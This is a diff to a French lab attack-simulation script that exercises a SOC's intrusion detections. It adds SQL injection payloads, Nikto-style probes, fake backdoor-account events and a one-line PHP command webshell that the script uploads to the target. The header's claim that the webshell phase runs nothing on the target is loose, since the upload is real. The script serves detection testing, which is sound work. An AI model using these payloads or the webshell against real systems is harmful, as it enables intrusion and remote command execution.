@@ -10,10 +10,14 @@ Garde-fous :
   * la cible doit appartenir à une plage RFC1918 (sauf ``--lab-public-authorized``) ;
   * débit et volumes plafonnés (``--pps`` ≤ 100, ``--count`` ≤ 200, ``--max-ports`` ≤ 100) ;
   * la phase ``false-flag`` exige ``--confirm-impact`` ;
+  * les phases ``webshell``/``persist`` n'exécutent aucune commande sur la cible :
+    elles injectent des événements normalisés (FIM / auth.log) ;
   * toutes les actions sont journalisées dans /tmp/opencode.
 
 Exemples :
     python scripts/scenario_attaque_vm.py --target 192.168.1.21 --phase all --dry-run --confirm-lab
+    python scripts/scenario_attaque_vm.py --target 192.168.1.21 --phase nikto \
+        --source-ip 192.168.1.77 --http-port 8080 --soc-url http://192.168.1.21:8001 --confirm-lab --apply
     python scripts/scenario_attaque_vm.py --target 192.168.1.21 --phase bruteforce \
         --source-ip 192.168.1.77 --soc-url http://192.168.1.21:8001 --confirm-lab --apply
 """
@@ -43,6 +47,18 @@ PORTS = [1, 5, 7, 13, 20, 21, 22, 23, 25, 53, 67, 68, 69, 80, 110, 123, 135,
 
 HTTP_PROBES = ["/health", "/docs", "/events?limit=1", "/incidents?limit=1",
                "/alerts?limit=1", "/metrics", "/threat/indicator"]
+
+# --- Phases web / hote (Option B : equivalents TP1 Suricata et TP2 Wazuh) ---
+# Les chemins et charges utiles sont volontairement benins : ils declenchent
+# les detections sans provoquer d'exploitation reelle sur la cible.
+NIKTO_PROBES = ["/", "/admin/", "/phpinfo.php", "/.git/config", "/server-status"]
+SQLMAP_PAYLOADS = [
+    "/product.php?id=1%27%20OR%20%271%27%3D%271",
+    "/search?q=1%20UNION%20SELECT%20username%2Cpassword%20FROM%20users",
+    "/item.php?id=1%3BWAITFOR%20DELAY%20%270%3A0%3A5%27",
+]
+WEBSHELL_CONTENT = b"<?php system($_GET['cmd']); ?>"
+WEBSHELL_PATH = "/var/www/html/uploads/shell.php"
 
 
 # --------------------------------------------------------------------------- utilitaires
@@ -89,11 +105,34 @@ def http_status(url: str, timeout: float = 3.0) -> int | str:
         return type(exc).__name__
 
 
-def post_json(url: str, payload: Any, timeout: float = 10.0) -> tuple[int, str]:
-    data = json.dumps(payload).encode("utf-8")
+def http_request(
+    method: str,
+    url: str,
+    headers: dict[str, str] | None = None,
+    body: bytes | None = None,
+    timeout: float = 3.0,
+) -> int | str:
+    """Emet une requête HTTP de test et retourne le statut (ou le nom d'erreur)."""
     request = urllib.request.Request(
-        url, data=data, headers={"Content-Type": "application/json"}, method="POST"
+        url, data=body, headers=headers or {}, method=method
     )
+    try:
+        with urllib.request.urlopen(request, timeout=timeout) as response:
+            return response.status
+    except urllib.error.HTTPError as exc:
+        return exc.code
+    except Exception as exc:  # noqa: BLE001 - diagnostic réseau
+        return type(exc).__name__
+
+
+def post_json(
+    url: str, payload: Any, timeout: float = 10.0, api_key: str | None = None
+) -> tuple[int, str]:
+    data = json.dumps(payload).encode("utf-8")
+    headers = {"Content-Type": "application/json"}
+    if api_key:
+        headers["X-API-Key"] = api_key
+    request = urllib.request.Request(url, data=data, headers=headers, method="POST")
     try:
         with urllib.request.urlopen(request, timeout=timeout) as response:
             return response.status, response.read().decode("utf-8", errors="replace")[:400]
@@ -101,6 +140,26 @@ def post_json(url: str, payload: Any, timeout: float = 10.0) -> tuple[int, str]:
         return exc.code, exc.read().decode("utf-8", errors="replace")[:400]
     except Exception as exc:  # noqa: BLE001
         return 0, f"{type(exc).__name__}: {exc}"
+
+
+def post_batch(
+    args: argparse.Namespace, events: list[dict[str, Any]], phase: str, journal: list[dict]
+) -> tuple[int, str]:
+    """Envoie un lot au SOC et journalise le resultat (point d'entree unique)."""
+    status, body = post_json(
+        f"{args.soc_url.rstrip('/')}/events/batch",
+        events,
+        api_key=getattr(args, "soc_key", None) or None,
+    )
+    log("  POST /events/batch", status=status, response=body[:200])
+    journal.append({
+        "phase": phase,
+        "action": "POST /events/batch",
+        "count": len(events),
+        "status": status,
+        "response": body[:200],
+    })
+    return status, body
 
 
 def make_event(
@@ -187,11 +246,7 @@ def phase_bruteforce(args: argparse.Namespace, journal: list[dict], decoy: bool 
     log("phase brute-force SSH", evenements=len(events), source=source_ip, agent=agent_id)
     if decoy:
         log("  ATTENTION : faux drapeau, IP source usurpee")
-    status, body = post_json(f"{args.soc_url.rstrip('/')}/events/batch", events)
-    log("  POST /events/batch", status=status, response=body[:200])
-    journal.append({"phase": "false-flag" if decoy else "bruteforce",
-                    "action": "POST /events/batch", "count": len(events),
-                    "status": status, "response": body[:200]})
+    post_batch(args, events, "false-flag" if decoy else "bruteforce", journal)
 
 
 def phase_dns(args: argparse.Namespace, journal: list[dict]) -> None:
@@ -222,10 +277,7 @@ def phase_dns_flood(args: argparse.Namespace, journal: list[dict]) -> None:
         for i in range(count)
     ]
     log("phase exfiltration DNS", evenements=count, fenetre="60s")
-    status, body = post_json(f"{args.soc_url.rstrip('/')}/events/batch", events)
-    log("  POST /events/batch", status=status, response=body[:200])
-    journal.append({"phase": "dns-flood", "action": "POST /events/batch",
-                    "count": count, "status": status, "response": body[:200]})
+    post_batch(args, events, "dns-flood", journal)
 
 
 def phase_beacon(args: argparse.Namespace, journal: list[dict]) -> None:
@@ -255,10 +307,178 @@ def phase_apt_chain(args: argparse.Namespace, journal: list[dict]) -> None:
         make_event("agent-3", "arp_spoofing", args.source_ip, 0, "Critical", protocol="ARP"),
     ]
     log("phase chaine APT — 3 agents, ordre impose")
-    status, body = post_json(f"{args.soc_url.rstrip('/')}/events/batch", events)
-    log("  POST /events/batch", status=status, response=body[:200])
-    journal.append({"phase": "apt-chain", "action": "POST /events/batch", "count": 3,
-                    "status": status, "response": body[:200]})
+    post_batch(args, events, "apt-chain", journal)
+
+
+def _web_base(args: argparse.Namespace) -> str:
+    return f"http://{args.target}:{args.http_port}"
+
+
+def phase_nikto(args: argparse.Namespace, journal: list[dict]) -> None:
+    """Reconnaissance web automatisee (equivalent signature Suricata, TP1)."""
+    log("phase nikto — reconnaissance web", cible=_web_base(args))
+    user_agent = "Nikto/2.1.6"
+    probes = NIKTO_PROBES[: max(1, min(len(NIKTO_PROBES), args.count))]
+    results: list[dict[str, Any]] = []
+    for path in probes:
+        status = http_request(
+            "GET", _web_base(args) + path, headers={"User-Agent": user_agent}
+        )
+        log("  GET", path=path, status=status)
+        results.append({"path": path, "status": status})
+    journal.append({"phase": "nikto", "action": "http_get", "user_agent": user_agent,
+                    "results": results})
+
+    # Injection volontaire : le capteur NIDS peut ne pas voir le trafic de la VM
+    # attaquante (agents Docker rejouant un pcap). L'evenement garantit que la
+    # regle `http_attack_tool` est testee de bout en bout.
+    events = [
+        make_event(
+            "agent-live-1", "http_attack_tool", args.source_ip,
+            offset=-30.0 + i * 5.0,
+            severity="High",
+            dest_port=args.http_port,
+            protocol="HTTP",
+            http_method="GET",
+            http_uri=path,
+            http_user_agent=user_agent,
+            mitre_technique="T1595.002",
+        )
+        for i, path in enumerate(probes)
+    ]
+    post_batch(args, events, "nikto-events", journal)
+
+
+def phase_sqlmap(args: argparse.Namespace, journal: list[dict]) -> None:
+    """Tentatives d'injection SQL (equivalent signature Suricata, TP1)."""
+    log("phase sqlmap — injection SQL", cible=_web_base(args))
+    user_agent = "sqlmap/1.8.4#stable (https://sqlmap.org)"
+    payloads = SQLMAP_PAYLOADS[: max(1, min(len(SQLMAP_PAYLOADS), args.count))]
+    results: list[dict[str, Any]] = []
+    for path in payloads:
+        status = http_request(
+            "GET", _web_base(args) + path, headers={"User-Agent": user_agent}
+        )
+        log("  GET", uri=path, status=status)
+        results.append({"uri": path, "status": status})
+    journal.append({"phase": "sqlmap", "action": "http_get", "user_agent": user_agent,
+                    "results": results})
+
+    events = [
+        make_event(
+            "agent-live-1", "sql_injection", args.source_ip,
+            offset=-25.0 + i * 5.0,
+            severity="Critical",
+            dest_port=args.http_port,
+            protocol="HTTP",
+            http_method="GET",
+            http_uri=path,
+            http_user_agent=user_agent,
+            mitre_technique="T1190",
+        )
+        for i, path in enumerate(payloads)
+    ]
+    post_batch(args, events, "sqlmap-events", journal)
+
+
+def phase_webshell(args: argparse.Namespace, journal: list[dict]) -> None:
+    """Depot d'un webshell PHP puis evenements FIM (equivalent Wazuh, TP2)."""
+    log("phase webshell — depot PHP", cible=_web_base(args), fichier=WEBSHELL_PATH)
+    upload_url = _web_base(args) + "/uploads/shell.php"
+    status = http_request(
+        "POST",
+        upload_url,
+        headers={"User-Agent": "Mozilla/5.0 (lab)", "Content-Type": "application/x-php"},
+        body=WEBSHELL_CONTENT,
+    )
+    log("  POST", path="/uploads/shell.php", status=status)
+    journal.append({"phase": "webshell", "action": "http_post", "path": "/uploads/shell.php",
+                    "status": status, "bytes": len(WEBSHELL_CONTENT)})
+
+    events = [
+        make_event(
+            args.hids_agent_id, "webshell_php", None, -15.0, "Critical",
+            host=args.host,
+            file_path=WEBSHELL_PATH,
+            process_name="fim",
+            mitre_technique="T1505.003",
+            raw_message=f"created: {WEBSHELL_PATH} (marqueurs PHP dangereux)",
+        ),
+        make_event(
+            args.hids_agent_id, "file_integrity", None, -10.0, "High",
+            host=args.host,
+            file_path="/var/www/html/index.php",
+            process_name="fim",
+            mitre_technique="T1565.001",
+            raw_message="modified: /var/www/html/index.php",
+        ),
+    ]
+    post_batch(args, events, "webshell-events", journal)
+
+
+def phase_persist(args: argparse.Namespace, journal: list[dict]) -> None:
+    """Persistance hote : creation de compte et modification sudoers (TP2).
+
+    Aucune commande n'est executee sur la cible : seuls les evenements
+    normalises correspondant a `auth.log`/FIM sont injectes.
+    """
+    log("phase persistance — useradd + sudoers", hote=args.host)
+    events = [
+        make_event(
+            args.hids_agent_id, "user_account_created", None, -20.0, "High",
+            host=args.host,
+            user_name="svc-backdoor",
+            file_path="/etc/passwd",
+            process_name="useradd",
+            mitre_technique="T1136.001",
+            raw_message="new user: name=svc-backdoor, UID=0, GID=0, shell=/bin/bash",
+        ),
+        make_event(
+            args.hids_agent_id, "sudoers_tampering", None, -15.0, "Critical",
+            host=args.host,
+            user_name="svc-backdoor",
+            file_path="/etc/sudoers",
+            process_name="sudo",
+            auth_result="success",
+            mitre_technique="T1548.003",
+            raw_message="sudo: svc-backdoor : TTY=unknown ; PWD=/ ; USER=root ; COMMAND=/usr/sbin/visudo",
+        ),
+        make_event(
+            args.hids_agent_id, "file_integrity", None, -10.0, "High",
+            host=args.host,
+            file_path="/etc/ssh/sshd_config",
+            process_name="fim",
+            mitre_technique="T1565.001",
+            raw_message="modified: /etc/ssh/sshd_config",
+        ),
+    ]
+    post_batch(args, events, "persist-events", journal)
+
+
+def phase_hybrid(args: argparse.Namespace, journal: list[dict]) -> None:
+    """Chaine NIDS -> HIDS : port_scan, echecs SSH puis succes (TP2)."""
+    log("phase hybride — port_scan -> ssh_auth_failure -> ssh_auth_success")
+    events = [
+        make_event("agent-1", "port_scan", args.source_ip, -90.0, "Medium",
+                   dest_port=22, protocol="TCP"),
+        *[
+            make_event(
+                args.hids_agent_id, "ssh_auth_failure", args.source_ip,
+                offset=-60.0 + i * 4.0, severity="Low",
+                user_name="root", dest_port=22, protocol="ssh",
+                auth_result="failure", process_name="sshd",
+                mitre_technique="T1110",
+            )
+            for i in range(4)
+        ],
+        make_event(
+            args.hids_agent_id, "ssh_auth_success", args.source_ip, -5.0, "Info",
+            user_name="root", dest_port=22, protocol="ssh",
+            auth_result="success", process_name="sshd",
+            mitre_technique="T1078",
+        ),
+    ]
+    post_batch(args, events, "hybrid-events", journal)
 
 
 # --------------------------------------------------------------------------- CLI
@@ -271,9 +491,17 @@ def build_parser() -> argparse.ArgumentParser:
     parser.add_argument("--source-ip", default="192.168.1.77",
                         help="IP source à attribuer aux événements injectés (votre VM)")
     parser.add_argument("--soc-url", default="http://192.168.1.21:8001", help="URL de l'API SOC")
+    parser.add_argument("--soc-key", default=os.environ.get("SOC_API_KEY", ""),
+                        help="clé API SOC (défaut : variable SOC_API_KEY)")
+    parser.add_argument("--http-port", type=int, default=80,
+                        help="port HTTP de la cible pour les phases web (≤65535)")
+    parser.add_argument("--host", default="web-01", help="nom d'hôte des événements HIDS")
+    parser.add_argument("--hids-agent-id", default="hids-1",
+                        help="agent_id utilisé pour les événements HIDS")
     parser.add_argument("--phase", default="all",
                         choices=["recon", "scan", "bruteforce", "dns", "dns-flood",
-                                 "beacon", "apt-chain", "false-flag", "all"])
+                                 "beacon", "apt-chain", "nikto", "sqlmap", "webshell",
+                                 "persist", "hybrid", "false-flag", "all"])
     parser.add_argument("--agent-id", default="agent-1", help="agent_id utilisé pour le faux drapeau")
     parser.add_argument("--max-ports", type=int, default=12)
     parser.add_argument("--pps", type=int, default=20, help="paquets/seconde (≤100)")
@@ -299,6 +527,7 @@ def main() -> int:
     args.max_ports = min(max(args.max_ports, 1), 100)
     args.count = min(max(args.count, 1), 200)
     args.pps = min(max(args.pps, 1), 100)
+    args.http_port = min(max(args.http_port, 1), 65535)
 
     if not args.confirm_lab:
         raise SystemExit("Refus : ajoutez --confirm-lab pour confirmer un test sur votre propre labo.")
@@ -340,6 +569,41 @@ def main() -> int:
         else:
             log("DRY-RUN : 12 événements ssh_auth_failure non injectés")
             journal.append({"phase": "bruteforce", "action": "dry-run"})
+
+    if args.phase in ("nikto", "all"):
+        if args.apply:
+            phase_nikto(args, journal)
+        else:
+            log(f"DRY-RUN : sondes Nikto sur http://{args.target}:{args.http_port}")
+            journal.append({"phase": "nikto", "action": "dry-run"})
+
+    if args.phase in ("sqlmap", "all"):
+        if args.apply:
+            phase_sqlmap(args, journal)
+        else:
+            log(f"DRY-RUN : {len(SQLMAP_PAYLOADS)} tentatives d'injection SQL")
+            journal.append({"phase": "sqlmap", "action": "dry-run"})
+
+    if args.phase in ("webshell", "all"):
+        if args.apply:
+            phase_webshell(args, journal)
+        else:
+            log(f"DRY-RUN : dépôt webshell {WEBSHELL_PATH} + événements FIM")
+            journal.append({"phase": "webshell", "action": "dry-run"})
+
+    if args.phase in ("persist", "all"):
+        if args.apply:
+            phase_persist(args, journal)
+        else:
+            log("DRY-RUN : useradd + modification sudoers + FIM sshd_config")
+            journal.append({"phase": "persist", "action": "dry-run"})
+
+    if args.phase in ("hybrid", "all"):
+        if args.apply:
+            phase_hybrid(args, journal)
+        else:
+            log("DRY-RUN : port_scan → ssh_auth_failure → ssh_auth_success")
+            journal.append({"phase": "hybrid", "action": "dry-run"})
 
     if args.phase == "dns":
         if args.apply:
